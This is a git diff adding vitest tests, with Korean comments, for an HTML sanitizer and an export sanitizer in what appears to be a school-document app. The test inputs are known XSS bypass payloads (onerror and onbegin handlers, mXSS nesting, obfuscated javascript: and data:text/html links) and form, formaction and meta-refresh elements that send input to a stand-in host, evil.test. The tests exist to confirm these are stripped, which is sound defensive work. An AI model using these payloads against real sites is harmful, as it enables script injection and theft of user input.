@@ -2,6 +2,7 @@ import { describe, it, expect } from 'vitest';
 import {
   isSafeHttpsUrl,
   sanitizeHtml,
+  sanitizeExportHtml,
   validateImportedTool,
   parseImportedTools,
 } from '../security';
@@ -71,6 +72,105 @@ describe('sanitizeHtml', () => {
     expect(result).not.toContain('<script>');
     expect(result).not.toContain('onclick');
     expect(result).toContain('본문');
+  });
+});
+
+// 예전 제거 목록이 놓치던 우회 경로와 문서 밖으로 값을 보내는 요소를 막는지 확인한다.
+describe('sanitizeHtml 공격 사례', () => {
+  const hasEventHandler = (html: string) => {
+    const box = document.createElement('div');
+    box.innerHTML = html;
+    return Array.from(box.querySelectorAll('*')).some(node =>
+      Array.from(node.attributes).some(attr => attr.name.toLowerCase().startsWith('on')));
+  };
+  const hrefs = (html: string) => {
+    const box = document.createElement('div');
+    box.innerHTML = html;
+    return Array.from(box.querySelectorAll('[href], [xlink\\:href]')).map(node =>
+      (node.getAttribute('href') ?? node.getAttribute('xlink:href') ?? '').replace(/\s/g, '').toLowerCase());
+  };
+
+  it.each([
+    ['img onerror', '<img src="x" onerror="alert(1)">'],
+    ['svg animate onbegin', '<svg><animate onbegin="alert(1)" attributeName="x" dur="1s"></animate></svg>'],
+    ['대소문자 섞인 핸들러', '<p OnMouseOver="alert(1)">본문</p>'],
+    ['math 변형 mXSS', '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)></style></mglyph></table></mtext></math>'],
+    ['noscript 안의 이미지', '<noscript><p title="</noscript><img src=x onerror=alert(1)>"></noscript>'],
+  ])('%s: 이벤트 핸들러를 남기지 않는다', (_name, payload) => {
+    expect(hasEventHandler(sanitizeHtml(payload))).toBe(false);
+    expect(hasEventHandler(sanitizeExportHtml(payload))).toBe(false);
+  });
+
+  it.each([
+    ['탭으로 끊은 javascript:', '<a href="java&#9;script:alert(1)">링크</a>'],
+    ['엔티티로 쓴 javascript:', '<a href="&#106;avascript:alert(1)">링크</a>'],
+    ['data:text/html 링크', '<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">링크</a>'],
+    ['svg xlink:href', '<svg><a xlink:href="javascript:alert(1)"><text>x</text></a></svg>'],
+  ])('%s: 실행 가능한 주소를 남기지 않는다', (_name, payload) => {
+    for (const href of hrefs(sanitizeHtml(payload))) {
+      expect(href.startsWith('javascript:')).toBe(false);
+      expect(href.startsWith('data:text/html')).toBe(false);
+    }
+  });
+
+  it('form·formaction으로 입력값을 문서 밖으로 보내지 못한다', () => {
+    const result = sanitizeHtml('<form action="https://evil.test"><input name="a"><button formaction="https://evil.test">보내기</button></form>');
+    expect(result).not.toContain('<form');
+    expect(result).not.toContain('formaction');
+    expect(result).not.toContain('evil.test');
+    expect(result).toContain('보내기');
+  });
+
+  it('base·meta refresh·srcdoc을 제거한다', () => {
+    const result = sanitizeHtml('<base href="https://evil.test/"><meta http-equiv="refresh" content="0;url=https://evil.test"><iframe srcdoc="<script>alert(1)</script>"></iframe><p>본문</p>');
+    expect(result).not.toContain('<base');
+    expect(result).not.toContain('<meta');
+    expect(result).not.toContain('srcdoc');
+    expect(result).toContain('<p>본문</p>');
+  });
+
+  it('조각 맨 앞의 <style>과 문서 서식(표·인라인 스타일·data 속성·내장 이미지)을 유지한다', () => {
+    const html = '<style>.q{color:red}</style><section class="question" data-question-id="q1"><table style="width:100%"><tr><td>1</td></tr></table><img src="data:image/png;base64,iVBORw0KGgo=" alt="그림"></section>';
+    const result = sanitizeHtml(html);
+    expect(result).toContain('<style>.q{color:red}</style>');
+    expect(result).toContain('data-question-id="q1"');
+    expect(result).toContain('style="width:100%"');
+    expect(result).toContain('src="data:image/png;base64,iVBORw0KGgo="');
+  });
+
+  it('전체 문서의 <head> 스타일은 유지하고 head의 base·meta는 버린다', () => {
+    const doc = '<!DOCTYPE html><html><head><base href="https://evil.test/"><meta http-equiv="refresh" content="0"><style>p{margin:0}</style></head><body><p>본문</p></body></html>';
+    const result = sanitizeHtml(doc);
+    expect(result).toBe('<style>p{margin:0}</style><p>본문</p>');
+  });
+});
+
+describe('sanitizeExportHtml(앱 밖으로 내보낼 때)', () => {
+  it('문서를 열 때 바로 불러오는 원격 이미지·CSS를 걷어 낸다', () => {
+    const html = [
+      '<style>@import url("https://tracker.test/a.css");.bg{background:url(https://tracker.test/p.png) no-repeat}</style>',
+      '<p style="background-image:url(//tracker.test/q.png)">본문</p>',
+      '<img src="https://tracker.test/pixel.gif" alt="추적">',
+      '<img srcset="https://tracker.test/2x.png 2x" alt="추적2">',
+      '<svg><image href="https://tracker.test/s.svg"></image></svg>',
+    ].join('');
+    const result = sanitizeExportHtml(html);
+    expect(result).not.toContain('tracker.test');
+    expect(result).not.toContain('@import');
+    expect(result).toContain('본문');
+  });
+
+  it('누르는 링크와 내장 이미지는 그대로 둔다', () => {
+    const html = '<a href="https://www.neis.go.kr">나이스</a><img src="data:image/png;base64,iVBORw0KGgo=" alt="그림">';
+    const result = sanitizeExportHtml(html);
+    expect(result).toContain('href="https://www.neis.go.kr"');
+    expect(result).toContain('src="data:image/png;base64,iVBORw0KGgo="');
+  });
+
+  it('앱 화면 정책은 원격 이미지를 남기고(앱 CSP가 막는다) 내보내기 정책만 지운다', () => {
+    const html = '<img src="https://example.test/a.png" alt="그림">';
+    expect(sanitizeHtml(html)).toContain('https://example.test/a.png');
+    expect(sanitizeExportHtml(html)).not.toContain('https://example.test/a.png');
   });
 });
 
